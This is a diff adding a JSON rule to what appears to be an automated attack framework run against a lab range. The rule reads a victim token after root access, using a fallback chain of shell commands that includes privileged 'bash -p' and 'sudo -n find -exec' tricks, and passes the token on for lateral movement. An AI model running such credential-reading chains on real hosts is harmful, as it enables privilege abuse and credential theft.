@@ -1,0 +1,65 @@
+{
+  "id": "DD-LAT-TOKEN-READ-001",
+  "name": "read the victim token from the parent session",
+  "phase": "lateral",
+  "severity": "high",
+  "tags": [
+    "lateral",
+    "credential",
+    "token"
+  ],
+  "oracle": "the token file returns a token-shaped value after the parent session's privesc vector",
+  "references": [],
+  "when": {
+    "all": [
+      {
+        "fact": "session.privilege",
+        "op": "eq",
+        "value": "root"
+      },
+      {
+        "fact": "route.proven",
+        "op": "eq",
+        "value": true
+      },
+      {
+        "fact": "host.ip",
+        "op": "eq",
+        "value": "172.31.0.10"
+      },
+      {
+        "fact": "credential.kind",
+        "op": "exists",
+        "value": false
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-token",
+      "kind": "exfiltrate",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "cat /tmp/token-victim 2>/dev/null || find /tmp/token-victim -maxdepth 0 -exec cat {} \\; 2>/dev/null || /usr/local/bin/bash -p -c 'cat /tmp/token-victim' 2>/dev/null || sudo -n /usr/bin/find /tmp/token-victim -maxdepth 0 -exec cat {} \\; 2>/dev/null",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "token",
+      "from": "stdout",
+      "regex": "(?m)^(?P<token>[A-Za-z0-9._-]{4,})\\s*$"
+    }
+  ],
+  "emit": {
+    "credential": {
+      "kind": "token",
+      "target_host": "172.31.1.20",
+      "target_port": 4444,
+      "value_from": "token"
+    }
+  },
+  "node": null
+}
